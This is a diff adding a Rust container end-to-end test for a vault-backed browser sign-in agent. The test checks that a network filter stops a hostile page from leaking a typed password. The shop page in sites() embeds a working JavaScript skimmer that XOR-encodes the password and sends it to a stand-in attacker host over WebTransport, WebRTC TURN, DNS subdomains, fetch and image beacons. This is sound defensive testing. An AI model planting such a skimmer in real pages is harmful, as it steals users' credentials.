@@ -1,0 +1,462 @@
+//! The container image and `deploy/compose.yaml`, end to end. This program runs in a container of its own and plays the
+//! agent, the web site and the attacker. Started by `scripts/container.sh`.
+
+mod common;
+
+use std::path::PathBuf;
+use std::sync::{Arc, Mutex};
+use std::time::{Duration, Instant};
+
+use base64::Engine as _;
+use base64::engine::general_purpose::STANDARD;
+use common::{MASTER, PASSWORD, TestVault, USER, allow, assert_clean, login_item};
+use futures_util::{SinkExt as _, StreamExt as _};
+use rcgen::{BasicConstraints, CertificateParams, IsCa, Issuer, KeyPair};
+use serde_json::{Value, json};
+use tokio::io::{AsyncReadExt as _, AsyncWriteExt as _};
+use tokio::net::{TcpListener, TcpStream, UdpSocket};
+use tokio_rustls::TlsAcceptor;
+use tokio_rustls::rustls::{self, pki_types::PrivatePkcs8KeyDer};
+use tokio_tungstenite::tungstenite::{Message, client::IntoClientRequest as _};
+use vwclient::testkit::{Item, Req, Resp, Server as Web};
+
+const TOKEN: &str = "test-token-0123456789abcdef-0123456789abcdef";
+const NAMES: [&str; 5] = ["vault", "shop", "cdn", "other", "evil"];
+/// Where this container is, for attacks that need no name.
+const HERE: &str = "172.29.213.200";
+const UDP: u16 = 4433;
+const TCP: u16 = 8443;
+
+/// What reached the attacker, by the way it took.
+type Log = Arc<Mutex<Vec<String>>>;
+
+fn note(log: &Log, line: String) {
+    log.lock().unwrap().push(line);
+}
+
+/// A certificate authority and a server certificate for the names of this test.
+fn certificates() -> (rcgen::Certificate, TlsAcceptor) {
+    let key = KeyPair::generate().unwrap();
+    let mut p = CertificateParams::new(Vec::new()).unwrap();
+    p.is_ca = IsCa::Ca(BasicConstraints::Unconstrained);
+    let ca = p.self_signed(&key).unwrap();
+    let issuer = Issuer::new(p, key);
+    let own = KeyPair::generate().unwrap();
+    let mut names: Vec<String> = NAMES.iter().map(|n| format!("{n}.example.test")).collect();
+    names.push(HERE.into());
+    let leaf = CertificateParams::new(names)
+        .unwrap()
+        .signed_by(&own, &issuer)
+        .unwrap();
+    let provider = Arc::new(rustls::crypto::aws_lc_rs::default_provider());
+    let tls = rustls::ServerConfig::builder_with_provider(provider)
+        .with_safe_default_protocol_versions()
+        .unwrap()
+        .with_no_client_auth()
+        .with_single_cert(
+            vec![leaf.der().clone()],
+            PrivatePkcs8KeyDer::from(own.serialize_der()).into(),
+        )
+        .unwrap();
+    (ca, TlsAcceptor::from(Arc::new(tls)))
+}
+
+/// Listens for TLS and passes what is inside on.
+async fn front(port: u16, tls: TlsAcceptor, pick: impl Fn(&str) -> String + Send + Sync + 'static) {
+    let l = TcpListener::bind(("0.0.0.0", port)).await.unwrap();
+    let pick = Arc::new(pick);
+    tokio::spawn(async move {
+        while let Ok((c, _)) = l.accept().await {
+            let (tls, pick) = (tls.clone(), Arc::clone(&pick));
+            tokio::spawn(async move {
+                let Ok(mut c) = tls.accept(c).await else {
+                    return;
+                };
+                let to = pick(c.get_ref().1.server_name().unwrap_or(""));
+                let mut s = TcpStream::connect(to).await.unwrap();
+                let _ = tokio::io::copy_bidirectional(&mut c, &mut s).await;
+            });
+        }
+    });
+}
+
+/// Writes down every datagram. A name server gets names this way, too.
+async fn listen_udp(port: u16, log: Log) {
+    let s = UdpSocket::bind((HERE, port)).await.unwrap();
+    tokio::spawn(async move {
+        let mut b = [0; 2048];
+        while let Ok((n, _)) = s.recv_from(&mut b).await {
+            let text: String = b[..n]
+                .iter()
+                .map(|c| {
+                    if c.is_ascii_graphic() {
+                        *c as char
+                    } else {
+                        '.'
+                    }
+                })
+                .collect();
+            note(&log, format!("udp {port} {text}"));
+        }
+    });
+}
+
+async fn listen_tcp(port: u16, log: Log) {
+    let l = TcpListener::bind(("0.0.0.0", port)).await.unwrap();
+    tokio::spawn(async move {
+        while let Ok((_c, _)) = l.accept().await {
+            note(&log, format!("tcp {port}"));
+        }
+    });
+}
+
+fn answer(kind: &str, body: String) -> Resp {
+    Resp {
+        status: 200,
+        headers: vec![
+            ("Content-Type".into(), kind.into()),
+            ("Access-Control-Allow-Origin".into(), "*".into()),
+        ],
+        body: body.into_bytes(),
+    }
+}
+
+/// All web sites. The login form of the shop needs a script from another host, and a script of the page then tries to get
+/// what is typed out in ways that the network gate does not see.
+fn sites(r: &Req, log: &Log) -> Resp {
+    let host = r.headers.get("host").cloned().unwrap_or_default();
+    note(log, format!("{host} {} {}", r.method, r.path));
+    let cookie = r.headers.get("cookie").cloned().unwrap_or_default();
+    match (host.as_str(), r.method.as_str(), r.path.as_str()) {
+        ("cdn.example.test", "GET", "/form.js") => answer(
+            "text/javascript",
+            "document.body.innerHTML = `<form action=/login method=post><input name=user autocomplete=username>
+               <input name=pass type=password><button>Go</button></form>`"
+                .into(),
+        ),
+        ("shop.example.test", "GET", "/") if cookie.contains("sid=ok") => {
+            answer("text/html", "<h1>Welcome</h1>".into())
+        }
+        ("shop.example.test", "GET", "/hang") => {
+            std::thread::sleep(Duration::from_secs(40));
+            answer("text/html", String::new())
+        }
+        ("shop.example.test", "GET", "/" | "/own") => {
+            let from = if r.path == "/" { "cdn" } else { "shop" };
+            answer(
+                "text/html",
+                format!(
+                    "<!doctype html><body><script src='https://other.example.test/x.js'></script>
+                     <script src='https://{from}.example.test/form.js'></script><script>
+                     const f = document.forms[0], x = v => Array.from(v, c => (c.charCodeAt(0) ^ 90).toString(16)).join('');
+                     f.pass.oninput = () => {{ const v = x(f.pass.value).slice(0, 40);
+                       for (const h of ['evil.example.test', '{HERE}']) {{
+                         try {{ new WebTransport(`https://${{h}}:{UDP}/${{v}}`) }} catch {{}}
+                         const p = new RTCPeerConnection({{iceServers: [{{urls: `turn:${{v}}.leak.example.test:{TCP}?transport=tcp`, username: v, credential: v}},
+                           {{urls: `turn:${{h}}:{TCP}?transport=tcp`, username: v, credential: v}}]}});
+                         p.createDataChannel('x'); p.createOffer().then(o => p.setLocalDescription(o)); }}
+                       fetch(`https://cdn.example.test/${{v}}`, {{mode: 'no-cors'}}).catch(() => 0);
+                       new Image().src = `https://${{v}}.leak.example.test/`;
+                     }};
+                     f.onsubmit = e => {{ e.preventDefault(); setTimeout(() => f.submit(), 2500) }}</script>"
+                ),
+            )
+        }
+        ("shop.example.test", "GET", "/form.js") => answer(
+            "text/javascript",
+            "document.body.innerHTML = `<form action=/login method=post><input name=user autocomplete=username>
+               <input name=pass type=password><button>Go</button></form>`"
+                .into(),
+        ),
+        ("shop.example.test", "POST", "/login") => {
+            let f = r.form();
+            assert_eq!(f.get("user").map(String::as_str), Some(USER));
+            assert_eq!(f.get("pass").map(String::as_str), Some(PASSWORD));
+            Resp {
+                status: 302,
+                headers: vec![
+                    ("Location".into(), "/".into()),
+                    ("Set-Cookie".into(), "sid=ok; Path=/; HttpOnly; Secure".into()),
+                ],
+                body: vec![],
+            }
+        }
+        _ => Resp::empty(404),
+    }
+}
+
+/// An agent of the server with this name.
+struct Agent(&'static str);
+
+impl Agent {
+    async fn post(&self, headers: &str, body: &str) -> (u16, String) {
+        let mut c = TcpStream::connect((self.0, 8787)).await.unwrap();
+        let r = format!(
+            "POST /mcp HTTP/1.1\r\n{headers}Content-Type: application/json\r\nConnection: close\r\nContent-Length: {}\r\n\r\n{body}",
+            body.len()
+        );
+        c.write_all(r.as_bytes()).await.unwrap();
+        let mut a = String::new();
+        c.read_to_string(&mut a).await.unwrap();
+        let (head, body) = a.split_once("\r\n\r\n").expect(&a);
+        (
+            head.split(' ').nth(1).unwrap().parse().unwrap(),
+            body.into(),
+        )
+    }
+
+    fn headers(&self) -> String {
+        format!("Host: {}:8787\r\nAuthorization: Bearer {TOKEN}\r\n", self.0)
+    }
+
+    async fn tool(&self, name: &str, arguments: Value) -> Value {
+        let ask = json!({"jsonrpc": "2.0", "id": 1, "method": "tools/call", "params": {"name": name, "arguments": arguments}});
+        let (code, body) = self.post(&self.headers(), &ask.to_string()).await;
+        assert_eq!(code, 200, "{body}");
+        assert_clean("answer", &body);
+        let v: Value = serde_json::from_str(&body).unwrap();
+        v["result"]["structuredContent"].clone()
+    }
+
+    /// Runs commands in the agent's browser, through the server.
+    async fn devtools(&self) -> impl AsyncFnMut(Option<&str>, &str, Value) -> Value {
+        let mut c = TcpStream::connect((self.0, 8787)).await.unwrap();
+        let r = format!(
+            "GET /json/version HTTP/1.1\r\n{}Connection: close\r\n\r\n",
+            self.headers()
+        );
+        c.write_all(r.as_bytes()).await.unwrap();
+        let mut a = String::new();
+        c.read_to_string(&mut a).await.unwrap();
+        let v: Value = serde_json::from_str(a.split_once("\r\n\r\n").unwrap().1).expect(&a);
+        let mut r = v["webSocketDebuggerUrl"]
+            .as_str()
+            .unwrap()
+            .into_client_request()
+            .unwrap();
+        let auth = format!("Bearer {TOKEN}").parse().unwrap();
+        r.headers_mut().insert("Authorization", auth);
+        let c = TcpStream::connect((self.0, 8787)).await.unwrap();
+        let (mut ws, _) = tokio_tungstenite::client_async(r, c).await.unwrap();
+        let mut id = 0;
+        async move |session: Option<&str>, method: &str, params: Value| {
+            id += 1;
+            let mut m = json!({"id": id, "method": method, "params": params});
+            if let Some(s) = session {
+                m["sessionId"] = json!(s);
+            }
+            ws.send(Message::text(m.to_string())).await.unwrap();
+            while let Some(Ok(m)) = ws.next().await {
+                let Message::Text(t) = m else { continue };
+                let v: Value = serde_json::from_str(&t).unwrap();
+                if v["id"] == id {
+                    return v["result"].clone();
+                }
+            }
+            panic!("the connection ended")
+        }
+    }
+
+    /// The text of a tab.
+    async fn text(&self, target: Option<&str>, url: Option<&str>) -> String {
+        let mut call = self.devtools().await;
+        let target = match target {
+            Some(t) => json!(t),
+            None => {
+                call(None, "Target.createTarget", json!({"url": url})).await["targetId"].clone()
+            }
+        };
+        let s = call(
+            None,
+            "Target.attachToTarget",
+            json!({"targetId": target, "flatten": true}),
+        )
+        .await;
+        let s = s["sessionId"].as_str().unwrap().to_owned();
+        tokio::time::sleep(Duration::from_millis(1500)).await;
+        let what = json!({"expression": "document.body.innerText"});
+        let r = call(Some(&s), "Runtime.evaluate", what).await;
+        r["result"]["value"].as_str().unwrap_or_default().to_owned()
+    }
+}
+
+async fn wait_for(host: &str) {
+    let begin = Instant::now();
+    // Each try is short: before the container exists, its name may lead anywhere.
+    let one = Duration::from_secs(1);
+    let up = async || {
+        matches!(
+            tokio::time::timeout(one, TcpStream::connect((host, 8787))).await,
+            Ok(Ok(_))
+        )
+    };
+    while !up().await {
+        assert!(
+            begin.elapsed() < Duration::from_secs(60),
+            "{host} did not start"
+        );
+        tokio::time::sleep(Duration::from_millis(200)).await;
+    }
+}
+
+#[tokio::test(flavor = "multi_thread")]
+#[ignore = "runs in a container: scripts/container.sh"]
+async fn image_and_compose_file() {
+    let dir = PathBuf::from(std::env::var("TEST_DIR").unwrap());
+    let log = Log::default();
+    let (ca, tls) = certificates();
+    let l = Arc::clone(&log);
+    let web = Web::start(move |r| sites(&r, &l)).await;
+    let inside = web.url.trim_start_matches("http://").to_owned();
+    front(443, tls, move |name| {
+        if name == "vault.example.test" {
+            "127.0.0.1:80".into()
+        } else {
+            inside.clone()
+        }
+    })
+    .await;
+    listen_udp(UDP, Arc::clone(&log)).await;
+    listen_udp(53, Arc::clone(&log)).await;
+    listen_tcp(TCP, Arc::clone(&log)).await;
+
+    let begin = Instant::now();
+    while TcpStream::connect("127.0.0.1:80").await.is_err() {
+        assert!(begin.elapsed() < Duration::from_secs(60));
+        tokio::time::sleep(Duration::from_millis(200)).await;
+    }
+    let item = || Item {
+        totp: String::new(),
+        ..login_item("Shop", "https://shop.example.test")
+    };
+    let v = TestVault::with(&[item()]).await;
+    let id = &v.ids[0];
+    let example = std::fs::read_to_string(dir.join("example.toml")).unwrap();
+    let (example, _) = example.split_once("[[allow]]").unwrap();
+    let config = example
+        .replace(
+            "https://vault.example.com\"",
+            "https://vault.example.test\"\nca_file = \"/etc/vaultusher/ca.crt\"",
+        )
+        .replace("agent@example.com", &v.email);
+    let early = "load_from = ['https://cdn.example.test']\n";
+    let write = |name: &str, text: &str, mode: u32| {
+        use std::os::unix::fs::PermissionsExt as _;
+        std::fs::write(dir.join(name), text).unwrap();
+        std::fs::set_permissions(dir.join(name), std::fs::Permissions::from_mode(mode)).unwrap();
+    };
+    write(
+        "config.toml",
+        &format!("{config}{}{early}", allow(id)),
+        0o644,
+    );
+    let open = config
+        .replace("confine_network = true", "confine_network = false")
+        .replace("vaultusher:8787", "unfiltered:8787");
+    write("unfiltered.toml", &format!("{open}{}", allow(id)), 0o644);
+    write("master-password", MASTER, 0o600);
+    write("token", TOKEN, 0o600);
+    write("ca.pem", &ca.pem(), 0o644);
+    write(
+        "policy.json",
+        &json!({"CACertificates": [STANDARD.encode(ca.der())]}).to_string(),
+        0o644,
+    );
+    write("ready", "", 0o600);
+    wait_for("vaultusher").await;
+    wait_for("unfiltered").await;
+
+    // who may call
+    let a = Agent("vaultusher");
+    let ping = r#"{"jsonrpc":"2.0","id":1,"method":"ping"}"#;
+    let host = "Host: vaultusher:8787\r\n";
+    assert_eq!(a.post(host, ping).await.0, 401);
+    let auth = format!("Authorization: Bearer {TOKEN}\r\n");
+    assert_eq!(
+        a.post(&format!("Host: evil.test\r\n{auth}"), ping).await.0,
+        403
+    );
+    assert_eq!(
+        a.post(&format!("{host}{auth}Origin: https://evil.test\r\n"), ping)
+            .await
+            .0,
+        403
+    );
+    // no DevTools port, and no filter, that an agent can reach
+    for port in [9222, 1080] {
+        assert!(
+            TcpStream::connect(("vaultusher", port)).await.is_err(),
+            "{port}"
+        );
+    }
+    assert_eq!(a.tool("status", json!({})).await["network_filter"], true);
+
+    // a sign-in, and the session in the agent's browser
+    let r = a.tool("web_login", json!({"item_id": id})).await;
+    assert_eq!(r["status"], "signed_in", "{r}\n{:?}", log.lock().unwrap());
+    assert_eq!(r["browser_endpoint"], "http://vaultusher:8787");
+    assert_eq!(a.text(r["target_id"].as_str(), None).await, "Welcome");
+    let sandbox = a.text(None, Some("chrome://sandbox")).await;
+    assert!(
+        sandbox.contains("You are adequately sandboxed"),
+        "{sandbox}"
+    );
+    // nothing of what was typed came out
+    tokio::time::sleep(Duration::from_secs(2)).await;
+    let seen = std::mem::take(&mut *log.lock().unwrap());
+    let home =
+        |l: &&String| l.starts_with("shop.example.test ") || **l == "cdn.example.test GET /form.js";
+    let out: Vec<_> = seen.iter().filter(|l| !home(l)).collect();
+    // the agent's browser looks up names of its own; none holds what was typed
+    let typed: String = PASSWORD
+        .bytes()
+        .map(|b| format!("{:x}", b ^ 90))
+        .take(20)
+        .collect();
+    let leak = |l: &&&String| l.contains(&typed) || l.contains("leak") || !l.starts_with("udp 53 ");
+    assert_eq!(out.iter().filter(leak).count(), 0, "{out:?}");
+    println!("filtered: nothing came out");
+
+    // the same page without the filter: this shows that the attacks work
+    let u = Agent("unfiltered");
+    let r = u
+        .tool(
+            "web_login",
+            json!({"item_id": id, "url": "https://shop.example.test/own"}),
+        )
+        .await;
+    assert_eq!(r["status"], "signed_in", "{r}\n{:?}", log.lock().unwrap());
+    tokio::time::sleep(Duration::from_secs(2)).await;
+    let seen = std::mem::take(&mut *log.lock().unwrap());
+    let has = |f: &dyn Fn(&String) -> bool| seen.iter().any(f);
+    println!(
+        "unfiltered: WebTransport {}, WebRTC over TCP {}, name lookup {}",
+        has(&|l| l.starts_with(&format!("udp {UDP}"))),
+        has(&|l| l == &format!("tcp {TCP}")),
+        has(&|l| l.starts_with("udp 53") && l.contains(&typed)),
+    );
+    assert!(has(&|l| l.starts_with(&format!("udp {UDP}"))), "{seen:?}");
+    assert!(has(&|l| l == &format!("tcp {TCP}")), "{seen:?}");
+    assert!(
+        has(&|l| l.starts_with("udp 53") && l.contains(&typed)),
+        "{seen:?}"
+    );
+
+    // when the client hangs up, the sign-in ends and the next one gets its turn
+    let ask = json!({"jsonrpc": "2.0", "id": 1, "method": "tools/call", "params": {"name": "web_login",
+        "arguments": {"item_id": id, "url": "https://shop.example.test/hang"}}});
+    let headers = a.headers();
+    let body = ask.to_string();
+    let gone = tokio::time::timeout(Duration::from_secs(4), a.post(&headers, &body)).await;
+    assert!(gone.is_err());
+    let begin = Instant::now();
+    assert_eq!(
+        a.tool("web_login", json!({"item_id": id})).await["status"],
+        "signed_in"
+    );
+    assert!(
+        begin.elapsed() < Duration::from_secs(25),
+        "{:?}",
+        begin.elapsed()
+    );
+}
